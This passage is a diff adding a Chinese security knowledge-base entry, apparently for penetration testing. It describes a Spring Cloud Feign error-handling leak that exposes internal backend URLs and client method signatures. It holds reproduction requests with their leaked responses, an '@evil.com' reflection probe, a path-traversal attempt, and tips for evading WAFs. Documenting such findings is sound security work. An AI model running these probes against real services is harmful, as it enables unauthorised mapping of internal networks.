@@ -1,0 +1,95 @@
+# Spring Cloud Feign 未捕获异常 → BFF /services/... 错误体泄露内部后端 URL 与客户端方法签名（并反射路径参数）
+
+## 原理
+BFF（Spring Boot + spring-cloud-openfeign）通过 `@FeignClient` 调下游微服务。
+下游返回非 2xx 时，Feign 抛 `FeignException`，其 `getMessage()` 形如：
+
+  [<status>] during [GET] to [https://<内部后端域名>/<env>/<path>/<...>?<query>]
+  [<ClientClass>#<method>(String,String[,String])]: [<下游错误体 JSON>]
+
+BFF 的全局异常处理器把这个 message 原样塞进错误响应（顶层 `message` 字段），
+于是匿名调用方一次性拿到：内部后端完整 URL、Feign 接口类名与方法签名、下游错误 DTO、traceID。
+同时路径参数被**原样**拼进下游 URL —— 等于告诉攻击者「这里存在可控注入点」。
+
+## 同一 BFF 内不同路由的三种表现（实测归纳）
+| 路由形态 | HTTP | 下游错误体 | 说明 |
+|---|---|---|---|
+| `/cep/{cep}?tipoRegistro=1` | 400 | `{"tipoErro":"VALIDACAO","erro":"CEP Inválido -> <值>"}` | 下游业务校验拒绝 → 异常被透传 |
+| `/cidade-estado/{cidadeEstado}` | 404 | `{"timestamp":...,"status":404,"error":"Not Found","path":".../estado//cidade/<值>"}` | 输入**必须含 `-`**（Cidade-Estado 以 `-` 分隔）才进入拼装内网 URL 的分支；下游 404 → 异常透传 |
+| `/cooperativa/...` | 200 | `[]` | 异常被兜底/入参校验未触达，**无泄露**——同模块下无泄露不代表整块失效 |
+
+## 复现
+
+### 1) 最小触发 A：单段路径参数（400）
+GET /services/localizarAgencia/cep/abc123?tipoRegistro=1 HTTP/2
+Host: <TARGET_HOST>
+User-Agent: Mozilla/5.0
+
+HTTP/2 400, application/json:
+{
+  "message": "[400] during [GET] to [https://<内部后端域名>/<env>/correspondente-bancario-entidade/cep/abc123?tipoRegistro=AGENCIA] [<ClientClass>#<method>(String,String)]: [{\"tipoErro\":\"VALIDACAO\",\"erro\":\"CEP Inválido -> abc123\"}]",
+  "statusCode": 400,
+  "status": "400 BAD_REQUEST",
+  "time": "<ts>",
+  "traceID": "<hex>"
+}
+
+### 2) 最小触发 B：复合参数（404，需含 '-'）
+GET /services/localizarAgencia/cidade-estado/XYZ--?tipoRegistro=AGENCIA HTTP/2
+Host: <TARGET_HOST>
+User-Agent: Mozilla/5.0
+
+HTTP/2 404, application/json:
+{
+  "message": "[404] during [GET] to [https://<内部后端域名>/gestent/v1/correspondente-bancario-entidade/estado//cidade/XYZ-?tipoRegistro=AGENCIA] [<ClientClass>#<method>(String,String,String)]: [{\"timestamp\":<ms>,\"status\":404,\"error\":\"Not Found\",\"path\":\"/gestent/v1/correspondente-bancario-entidade/estado//cidade/XYZ-\"}]",
+  "statusCode": 404,
+  "status": "404 NOT_FOUND",
+  "time": "<ts>",
+  "traceID": "<hex>"
+}
+
+注意第二个例子：下游 URL 里出现 `estado//cidade/XYZ-`，说明字段被按 `-` 拆分后分别拼进两条路径段，
+输入 `XYZ--` 产生空段与 `XYZ-`——**再次证明参数被原样拼装进内网 URL**。
+
+### 3) 反射验证
+GET /services/localizarAgencia/cep/%40evil.com?tipoRegistro=1
+→ 内部 URL 段 /cep/%40evil.com，错误文案 "CEP Inválido -> @evil.com"
+
+GET /services/localizarAgencia/cidade-estado/AAA--?tipoRegistro=AGENCIA
+→ 内部 URL 段变为 .../cidade/AAA-，错误 DTO 的 path 同步变化
+
+### 4) 对照（排除统一拦截/伪响应）
+换不同非法输入，若错误体仍稳定包含内部域名 + Feign 客户端签名，且内容随输入变化，
+则为选择性异常透传；若返固定长度 HTML 拦截页，则被 WAF 拦，不算命中。
+
+## 判据
+1. HTTP 非 2xx + JSON 错误体；
+2. 体内出现 Feign 特征串
+   `[<status> ] during [<METHOD>] to [<URL>] [<ClientClass>#<method>(<sig>)]`；
+3. 该 URL 主机名 ≠ 当前访问域名（内部/云内后端），通常带环境前缀；
+4. 路径参数原样出现在该内部 URL 中（反射）。
+
+抽取内部资产：
+grep -oE 'https?://[^]"]+' resp.json | sort -u
+
+## 升级尝试的结果（负向记录）
+- `..%2F..%2F` 塞进路径参数 → Akamai 403，路径穿越/SSRF 不成立。
+- `/cooperativa/...` 非法输入 → 200 `[]`，无异常透传，无泄露。
+
+## 失败原因
+- 本机代理污染：拿到代理页而非真实错误体 → 必须 --noproxy '*'。
+- 参数形态不对：复合参数喂不含 `-` 的值可能不走拼装分支；单据型端点非法值可能被兜底返回 `[]` → 换形态/换同模块其它路由。
+- Edge WAF（Akamai/F5）按 URL×方法拦截，返回 HTML 拦截页 → 换参数形态 / 换同模块其它路由。
+- 下游对参数做了白名单清洗 → 泄露仍在，但 SSRF/注入不成立，不要硬说成 SSRF。
+- 全局异常处理器已改为通用文案 → 该点失效，改扫同域其它 /services/ 模块。
+
+## 影响
+- 内网拓扑测绘：拿到内部后端域名、环境名（prd/uat）、微服务路径规范。
+- Feign 契约还原：类名 + 方法名 + 形参类型/个数 = 接口语义。
+- traceID 说明下游链路真实执行（可佐证非伪造响应）。
+- 反射证明存在可控路径参数，为 SSRF / 注入尝试定位确切目标；本身不直接泄露客户数据。
+
+## 与相邻条目差异
+- kb:feign-500-error-body-internal-url-and-method-signature-leak：同机理（FeignException 透传），
+  但入口形态为 /<app>/api/v1.0/...、F5 ASM 前置、500 回显、并附「合法值 200 vs 非法值 500」oracle 对照。
+- 本条：/services/<svc>/... 形态、Akamai 前置、400/404 双形态回显（见上表），重点是**路径参数反射进下游 URL**。
